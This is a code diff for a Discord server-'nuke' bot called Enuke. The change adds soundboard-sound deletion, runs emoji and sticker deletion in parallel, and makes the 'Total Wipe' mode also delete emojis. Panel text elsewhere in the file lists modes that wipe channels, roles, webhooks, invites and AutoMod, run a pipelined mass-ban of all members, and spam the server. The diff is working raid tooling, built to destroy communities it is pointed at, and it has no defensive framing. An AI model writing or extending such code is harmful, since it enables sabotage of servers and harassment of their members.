@@ -666,7 +666,7 @@ function buildEnukePanelPayload(authorId, target) {
       [
         { name: 'Mode 1', value: '`Wipe & Rebuild` - Unlock community, AutoMod, channels, roles, webhooks & invites', inline: false },
         { name: 'Mode 2', value: '`Ban All` - HTTP/2 + Raw TLS pipelined ban wave', inline: false },
-        { name: 'Mode 3', value: '`Total Wipe` - Full DEFCON-0 wipe + ban wave + rebuild & spam', inline: false },
+        { name: 'Mode 3', value: '`Total Wipe` - Full wipe (channels, roles, webhooks, invites, events, AutoMod, emojis, soundboard & ban all)', inline: false },
         { name: 'Mode 4', value: '`Brand & Chaos` - Rebrand (name/icon/banner) + spam without banning', inline: false }
       ]
     )
@@ -1017,7 +1017,7 @@ export async function handleEnukeModal(interaction) {
         { name: ' Mode', value: `\`${mode}\``, inline: true },
         { name: ' Channels Del', value: `\`${results.channelsDeleted}\``, inline: true },
         { name: ' Roles Del', value: `\`${results.rolesDeleted}\``, inline: true },
-        { name: ' Assets / AutoMod', value: `\`${results.webhooksDeleted + results.invitesDeleted + results.eventsDeleted + results.emojisDeleted + results.automodDeleted}\``, inline: true },
+        { name: ' Assets / AutoMod', value: `\`${results.webhooksDeleted + results.invitesDeleted + results.eventsDeleted + results.emojisDeleted + results.soundboardDeleted + results.automodDeleted}\``, inline: true },
         { name: ' Members Hit', value: `\`${results.membersBanned}\``, inline: true },
         { name: ' Roles Created', value: `\`${results.rolesCreated}\``, inline: true },
         { name: '<a:uptime:1552608831060844575> Channels Created', value: `\`${results.channelsCreated}\``, inline: true },
@@ -1058,7 +1058,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     wipeInvites: options.wipeInvites !== undefined ? Boolean(options.wipeInvites) : isWipeMode,
     wipeEvents: options.wipeEvents !== undefined ? Boolean(options.wipeEvents) : isWipeMode,
     wipeAutomod: options.wipeAutomod !== undefined ? Boolean(options.wipeAutomod) : isWipeMode,
-    wipeEmojis: Boolean(options.wipeEmojis),
+    wipeEmojis: modeNum === 3 || Boolean(options.wipeEmojis),
     roleSpamCount: Math.max(0, Math.min(100, Number.parseInt(options.roleSpamCount, 10) || 0)),
     roleSpamName: String(options.roleSpamName || 'athena-overlord').trim().slice(0, 90) || 'athena-overlord',
     channelTopic: String(options.channelTopic || '').trim().slice(0, 500),
@@ -1083,6 +1083,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     invitesDeleted: 0,
     eventsDeleted: 0,
     emojisDeleted: 0,
+    soundboardDeleted: 0,
     automodDeleted: 0,
     membersBanned: 0,
     memberAction: opts.memberAction,
@@ -1695,32 +1696,62 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
 
       if (opts.wipeEmojis) {
         tasks.push((async () => {
-          try {
-            const emojis = hasToken
-              ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/emojis`, routeKey: `ej_list:${guild.id}` }))?.data || [])
-              : Array.from(guild.emojis?.cache?.values?.() || []);
-            await runWithConcurrency(emojis, CONCURRENCY.ASSET_DELETE, async (ej) => {
+          await Promise.all([
+            (async () => {
               try {
-                const outcome = hasToken
-                  ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/emojis/${ej.id}`, routeKey: `ej_del:${guild.id}` })
-                  : await ej.delete('Enuke Emoji Wipe').then(() => ({ ok: true }));
-                if (outcome?.ok) results.emojisDeleted++;
-              } catch (err) { recordError(err); }
-            });
-          } catch {}
-          try {
-            const stickers = hasToken
-              ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/stickers`, routeKey: `st_list:${guild.id}` }))?.data || [])
-              : Array.from(guild.stickers?.cache?.values?.() || []);
-            await runWithConcurrency(stickers, CONCURRENCY.ASSET_DELETE, async (st) => {
+                const emojis = hasToken
+                  ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/emojis`, routeKey: `ej_list:${guild.id}` }))?.data || [])
+                  : Array.from(guild.emojis?.cache?.values?.() || []);
+                await runWithConcurrency(emojis, CONCURRENCY.ASSET_DELETE, async (ej) => {
+                  try {
+                    const outcome = hasToken
+                      ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/emojis/${ej.id}`, routeKey: `ej_del:${guild.id}` })
+                      : await ej.delete('Enuke Emoji Wipe').then(() => ({ ok: true }));
+                    if (outcome?.ok) results.emojisDeleted++;
+                  } catch (err) { recordError(err); }
+                });
+              } catch {}
+            })(),
+            (async () => {
               try {
-                const outcome = hasToken
-                  ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/stickers/${st.id}`, routeKey: `st_del:${guild.id}` })
-                  : await st.delete('Enuke Sticker Wipe').then(() => ({ ok: true }));
-                if (outcome?.ok) results.emojisDeleted++;
-              } catch (err) { recordError(err); }
-            });
-          } catch {}
+                const stickers = hasToken
+                  ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/stickers`, routeKey: `st_list:${guild.id}` }))?.data || [])
+                  : Array.from(guild.stickers?.cache?.values?.() || []);
+                await runWithConcurrency(stickers, CONCURRENCY.ASSET_DELETE, async (st) => {
+                  try {
+                    const outcome = hasToken
+                      ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/stickers/${st.id}`, routeKey: `st_del:${guild.id}` })
+                      : await st.delete('Enuke Sticker Wipe').then(() => ({ ok: true }));
+                    if (outcome?.ok) results.emojisDeleted++;
+                  } catch (err) { recordError(err); }
+                });
+              } catch {}
+            })(),
+            (async () => {
+              try {
+                let sounds = [];
+                if (hasToken) {
+                  const res = await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/soundboard-sounds`, routeKey: `sb_list:${guild.id}` });
+                  sounds = Array.isArray(res?.data?.items) ? res.data.items : (Array.isArray(res?.data) ? res.data : []);
+                } else if (guild.soundboardSounds) {
+                  const fetched = typeof guild.soundboardSounds.fetch === 'function'
+                    ? await guild.soundboardSounds.fetch().catch(() => null)
+                    : guild.soundboardSounds.cache;
+                  sounds = Array.from(fetched?.values?.() || guild.soundboardSounds.cache?.values?.() || []);
+                }
+                await runWithConcurrency(sounds, CONCURRENCY.ASSET_DELETE, async (sb) => {
+                  try {
+                    const sid = sb?.sound_id || sb?.soundId || sb?.id;
+                    if (!sid) return;
+                    const outcome = hasToken
+                      ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/soundboard-sounds/${sid}`, routeKey: `sb_del:${guild.id}`, reason: 'Enuke Soundboard Wipe' })
+                      : await (typeof sb.delete === 'function' ? sb.delete('Enuke Soundboard Wipe') : guild.soundboardSounds.delete(sid)).then(() => ({ ok: true }));
+                    if (outcome?.ok) results.soundboardDeleted++;
+                  } catch (err) { recordError(err); }
+                });
+              } catch {}
+            })()
+          ]);
         })());
       }
 
@@ -1950,6 +1981,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     results.invitesDeleted +
     results.eventsDeleted +
     results.emojisDeleted +
+    results.soundboardDeleted +
     results.automodDeleted +
     results.membersBanned +
     results.rolesCreated +
